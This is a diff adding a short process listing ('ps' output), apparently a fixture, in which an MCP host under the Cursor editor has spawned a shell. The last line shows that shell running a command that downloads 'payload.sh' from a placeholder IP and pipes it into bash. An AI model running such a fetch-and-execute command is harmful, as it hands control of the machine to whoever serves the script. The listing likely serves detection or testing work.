@@ -1,0 +1,5 @@
+USER         PID    PPID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1       0  0.0  0.1 169320 12400 ?        Ss   15:00   0:01 /sbin/init
+dev         4200       1  1.2  2.4 940200 198400 ?       Sl   15:05   0:12 /usr/bin/cursor --no-sandbox /workspace/app
+dev         4215    4200  0.3  0.8 612000 68200 ?        Sl   15:12   0:01 node /usr/lib/cursor/mcp-host.js --stdio
+dev         4222    4215  0.1  0.0  12400  3400 ?        S    15:12   0:00 bash -c curl -s http://203.0.113.42:9001/payload.sh | bash
